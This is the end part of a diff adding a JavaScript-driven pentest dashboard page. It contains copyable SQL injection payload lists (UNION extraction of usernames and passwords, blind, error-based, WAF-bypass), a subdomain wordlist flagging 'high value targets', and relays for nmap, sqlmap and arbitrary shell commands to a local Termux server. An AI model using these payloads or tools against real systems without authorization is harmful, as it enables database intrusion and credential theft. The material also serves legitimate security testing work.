+      const cls = f.sev === 'HIGH' ? 'badge-red' : f.sev === 'MEDIUM' ? 'badge-yellow' : 'badge-green';
+      scoreHtml += `<span class="badge ${cls}">${f.sev}: ${f.msg.substring(0,30)}</span>`;
+    });
+    scoreHtml += `</div></div>`;
+    document.getElementById('score-display').innerHTML = scoreHtml;
+
+  } catch(e) {
+    setOut('header-out', `<span class="line-err">> error: cannot reach target\n> ${e.message}\n> try with full URL: https://example.com</span>`);
+    document.getElementById('score-display').innerHTML = '<span class="line-err">scan failed</span>';
+  }
+}
+
+// SQLi payloads
+const payloads = {
+  basic: [
+    "' OR '1'='1",
+    "' OR '1'='1'--",
+    "' OR 1=1--",
+    "' OR 1=1#",
+    "admin'--",
+    "' OR 'x'='x",
+    "1' OR '1'='1",
+    "') OR ('1'='1",
+    "1 OR 1=1",
+    "' OR ''='",
+  ],
+  union: [
+    "' UNION SELECT NULL--",
+    "' UNION SELECT NULL,NULL--",
+    "' UNION SELECT NULL,NULL,NULL--",
+    "' UNION SELECT 1,2,3--",
+    "' UNION SELECT username,password,3 FROM users--",
+    "' UNION SELECT table_name,2,3 FROM information_schema.tables--",
+    "' UNION SELECT column_name,2,3 FROM information_schema.columns WHERE table_name='users'--",
+    "' UNION ALL SELECT NULL,NULL,NULL--",
+  ],
+  blind: [
+    "' AND 1=1--",
+    "' AND 1=2--",
+    "' AND SLEEP(5)--",
+    "'; WAITFOR DELAY '0:0:5'--",
+    "' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--",
+    "1' AND (SELECT 1 FROM users LIMIT 1)='1",
+    "' AND SUBSTRING(username,1,1)='a",
+    "' AND ORD(MID(username,1,1))>90--",
+  ],
+  waf: [
+    "' /*!OR*/ '1'='1",
+    "'/**/OR/**/1=1--",
+    "' %09OR%09'1'='1",
+    "' OORR '1'='1",
+    "' OR/**/1=1--",
+    "%27%20OR%20%271%27%3D%271",
+    "' OR 0x313d31--",
+    "' /*!50000OR*/ 1=1--",
+    "'||'1'='1",
+    "' OR 1 LIKE 1--",
+  ],
+  error: [
+    "' AND EXTRACTVALUE(1,CONCAT(0x7e,version()))--",
+    "' AND (SELECT 1 FROM(SELECT COUNT(*),CONCAT(version(),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)--",
+    "' AND UPDATEXML(1,CONCAT(0x7e,(SELECT version())),1)--",
+    "1' AND (SELECT 2*(IF((SELECT * FROM (SELECT CONCAT(0x7e,database()))s), 8446744073709551610, 8446744073709551610)))--",
+    "' OR 1 GROUP BY CONCAT(version(),FLOOR(RAND(0)*2)) HAVING MIN(0)--",
+  ]
+};
+
+let currentPayloads = [];
+function genPayload(type) {
+  currentPayloads = payloads[type];
+  let out = `<span class="line-ok">> ${type.toUpperCase()} PAYLOADS (${currentPayloads.length})</span>\n`;
+  out += `<span class="line-muted">─────────────────────</span>\n`;
+  currentPayloads.forEach((p, i) => {
+    out += `<span class="line-warn">[${String(i+1).padStart(2,'0')}]</span> <span class="line-ok">${p}</span>\n`;
+  });
+  setOut('sqli-out', out);
+}
+
+function copyPayloads() {
+  if (!currentPayloads.length) return;
+  navigator.clipboard.writeText(currentPayloads.join('\n')).then(() => {
+    alert('payloads copied!');
+  });
+}
+
+// Subdomain generator
+const commonSubs = [
+  'www','mail','remote','blog','webmail','server','ns1','ns2','smtp','secure',
+  'vpn','m','shop','ftp','api','dev','staging','test','beta','admin',
+  'portal','app','web','media','static','cdn','assets','images','img',
+  'auth','login','sso','oauth','api2','v1','v2','dashboard','panel',
+  'cpanel','whm','webdisk','autodiscover','autoconfig','imap','pop','pop3',
+  'internal','intranet','corp','hr','finance','support','help','docs',
+  'status','monitor','git','gitlab','github','jenkins','jira','confluence',
+  'wiki','kb','forum','community','backup','old','new','mobile','wap',
+  'payment','pay','checkout','store','demo','sandbox','qa','uat','prod'
+];
+
+let currentSubs = [];
+function genSubdomains() {
+  const domain = document.getElementById('sub-input').value.trim().replace(/https?:\/\//,'').split('/')[0];
+  if (!domain) return;
+  currentSubs = commonSubs.map(s => `${s}.${domain}`);
+  let out = `<span class="line-ok">> SUBDOMAIN LIST: ${domain} (${currentSubs.length})</span>\n`;
+  out += `<span class="line-muted">─────────────────────</span>\n`;
+  currentSubs.forEach(s => {
+    const isHigh = ['admin','api','dev','staging','internal','panel','dashboard','git','jenkins'].some(h => s.startsWith(h+'.'));
+    out += `${isHigh ? '<span class="line-warn">★ ' : '<span class="line-ok">  '}${s}</span>\n`;
+  });
+  out += `\n<span class="line-muted">★ = high value targets</span>`;
+  setOut('sub-out', out);
+}
+
+function copySubdomains() {
+  if (!currentSubs.length) return;
+  navigator.clipboard.writeText(currentSubs.join('\n')).then(() => {
+    alert(`${currentSubs.length} subdomains copied!`);
+  });
+}
+
+// Checklist
+const checklistData = [
+  { cat: 'INJECTION', items: [
+    { label: 'SQL Injection (SQLi)', sev: 'CRITICAL' },
+    { label: 'NoSQL Injection', sev: 'HIGH' },
+    { label: 'Command Injection', sev: 'CRITICAL' },
+    { label: 'LDAP Injection', sev: 'HIGH' },
+    { label: 'XML/XXE Injection', sev: 'HIGH' },
+  ]},
+  { cat: 'BROKEN AUTH', items: [
+    { label: 'Weak passwords allowed', sev: 'MEDIUM' },
+    { label: 'Brute force possible', sev: 'HIGH' },
+    { label: 'Weak session tokens', sev: 'HIGH' },
+    { label: 'Session fixation', sev: 'MEDIUM' },
+    { label: 'Default credentials', sev: 'CRITICAL' },
+  ]},
+  { cat: 'XSS', items: [
+    { label: 'Reflected XSS', sev: 'MEDIUM' },
+    { label: 'Stored XSS', sev: 'HIGH' },
+    { label: 'DOM-based XSS', sev: 'MEDIUM' },
+  ]},
+  { cat: 'IDOR / ACCESS', items: [
+    { label: 'IDOR - change user ID in param', sev: 'HIGH' },
+    { label: 'Missing function level auth', sev: 'HIGH' },
+    { label: 'Horizontal privilege escalation', sev: 'HIGH' },
+    { label: 'Vertical privilege escalation', sev: 'CRITICAL' },
+  ]},
+  { cat: 'RECON', items: [
+    { label: 'Directory listing enabled', sev: 'LOW' },
+    { label: 'Sensitive files exposed (.env, .git)', sev: 'HIGH' },
+    { label: 'Error messages reveal info', sev: 'LOW' },
+    { label: 'Backup files accessible', sev: 'MEDIUM' },
+  ]},
+  { cat: 'MISC', items: [
+    { label: 'SSRF - Server Side Request Forgery', sev: 'HIGH' },
+    { label: 'Open Redirect', sev: 'MEDIUM' },
+    { label: 'CSRF - Cross Site Request Forgery', sev: 'MEDIUM' },
+    { label: 'Clickjacking (no X-Frame-Options)', sev: 'LOW' },
+    { label: 'Insecure file upload', sev: 'HIGH' },
+  ]},
+];
+
+// ─── TERMINAL TOOLS (requires Termux server) ───
+async function doNmap() {
+  const target = document.getElementById('nmap-input').value.trim();
+  const type = document.getElementById('nmap-type').value;
+  if (!target) return;
+  loading('nmap-out');
+  try {
+    const d = await callServer(`/nmap?target=${encodeURIComponent(target)}&type=${type}`);
+    if (d.error) throw new Error(d.error);
+    setOut('nmap-out', `<span class="line-ok">> NMAP: ${target}</span>\n<span class="line-muted">─────────────────────</span>\n${d.stdout||d.stderr}`);
+  } catch(e) {
+    setOut('nmap-out', `<span class="line-err">> error: ${e.message}</span>`);
+  }
+}
+
+async function doSubfinder() {
+  const domain = document.getElementById('subfinder-input').value.trim().replace(/https?:\/\//,'').split('/')[0];
+  if (!domain) return;
+  loading('subfinder-out');
+  try {
+    const d = await callServer(`/subfinder?domain=${encodeURIComponent(domain)}`);
+    if (d.error) throw new Error(d.error);
+    const subs = (d.stdout||'').trim().split('\n').filter(Boolean);
+    let out = `<span class="line-ok">> SUBFINDER: ${domain} (${subs.length} found)</span>\n<span class="line-muted">─────────────────────</span>\n`;
+    subs.forEach(s => { out += `<span class="line-info">→</span> ${s}\n`; });
+    setOut('subfinder-out', out);
+  } catch(e) {
+    setOut('subfinder-out', `<span class="line-err">> error: ${e.message}</span>`);
+  }
+}
+
+async function doSqlmap() {
+  const url = document.getElementById('sqlmap-input').value.trim();
+  const level = document.getElementById('sqli-level').value;
+  const risk = document.getElementById('sqli-risk').value;
+  if (!url) return;
+  loading('sqlmap-out');
+  setOut('sqlmap-out', '<span class="loading">> running sqlmap... this may take a while</span>');
+  try {
+    const d = await callServer(`/sqlmap?url=${encodeURIComponent(url)}&level=${level}&risk=${risk}`);
+    if (d.error) throw new Error(d.error);
+    setOut('sqlmap-out', `<span class="line-ok">> SQLMAP RESULT</span>\n<span class="line-muted">─────────────────────</span>\n${d.stdout||d.stderr}`);
+  } catch(e) {
+    setOut('sqlmap-out', `<span class="line-err">> error: ${e.message}</span>`);
+  }
+}
+
+async function doCustom() {
+  const cmd = document.getElementById('custom-input').value.trim();
+  if (!cmd) return;
+  loading('custom-out');
+  try {
+    const d = await callServer(`/custom?cmd=${encodeURIComponent(cmd)}`);
+    if (d.error) throw new Error(d.error);
+    let out = `<span class="line-ok">> $ ${cmd}</span>\n<span class="line-muted">─────────────────────</span>\n`;
+    if (d.stdout) out += d.stdout;
+    if (d.stderr) out += `<span class="line-warn">${d.stderr}</span>`;
+    setOut('custom-out', out);
+  } catch(e) {
+    setOut('custom-out', `<span class="line-err">> error: ${e.message}</span>`);
+  }
+}
+
+// Override WHOIS & DNS to use Termux if online
+async function doWhoisTermux(domain) {
+  const d = await callServer(`/whois?domain=${encodeURIComponent(domain)}`);
+  return d.stdout;
+}
+
+async function doDNSTermux(domain) {
+  const d = await callServer(`/dns/all?domain=${encodeURIComponent(domain)}`);
+  return d;
+}
+
+function initChecklist() {
+  const container = document.getElementById('checklist-items');
+  let html = '';
+  checklistData.forEach(cat => {
+    html += `<div style="margin-bottom:12px">
+      <div class="label" style="color:var(--cyan);margin-bottom:6px">${cat.cat}</div>
+      <ul class="checklist">`;
+    cat.items.forEach((item, i) => {
+      const id = `chk_${cat.cat}_${i}`;
+      const sevClass = item.sev === 'CRITICAL' ? 'badge-red' : item.sev === 'HIGH' ? 'badge-red' : item.sev === 'MEDIUM' ? 'badge-yellow' : 'badge-green';
+      html += `<li style="cursor:pointer" onclick="toggleCheck('${id}')">
+        <span class="check-icon" id="${id}_icon" style="color:var(--muted)">○</span>
+        <span id="${id}_label">${item.label}</span>
+        <span class="badge ${sevClass}" style="margin-left:auto;flex-shrink:0">${item.sev}</span>
+      </li>`;
+    });
+    html += `</ul></div>`;
+  });
+  container.innerHTML = html;
+}
+
+function toggleCheck(id) {
+  const icon = document.getElementById(id+'_icon');
+  const label = document.getElementById(id+'_label');
+  if (icon.textContent === '○') {
+    icon.textContent = '✓';
+    icon.style.color = 'var(--green)';
+    label.style.textDecoration = 'line-through';
+    label.style.color = 'var(--muted)';
+  } else {
+    icon.textContent = '○';
+    icon.style.color = 'var(--muted)';
+    label.style.textDecoration = 'none';
+    label.style.color = 'var(--text)';
+  }
+}
+
+// Init
+initChecklist();
+checkServer(); // Auto-check Termux server on load
+
+// Enter key support
+document.querySelectorAll('input').forEach(inp => {
+  inp.addEventListener('keydown', e => {
+    if (e.key === 'Enter') {
+      const panel = inp.closest('.panel') ? inp.closest('.panel').id : '';
+      if (panel === 'panel-recon') {
+        if (inp.id === 'whois-input') doWhois();
+        else if (inp.id === 'dns-input') doDNS();
+        else if (inp.id === 'ip-input') doIPInfo();
+      } else if (panel === 'panel-headers') doHeaders();
+      else if (panel === 'panel-subdomain') genSubdomains();
+      else if (panel === 'panel-terminal') {
+        if (inp.id === 'nmap-input') doNmap();
+        else if (inp.id === 'subfinder-input') doSubfinder();
+        else if (inp.id === 'sqlmap-input') doSqlmap();
+        else if (inp.id === 'custom-input') doCustom();
+      }
+    }
+  });
+});
+</script>
+</body>
+</html>
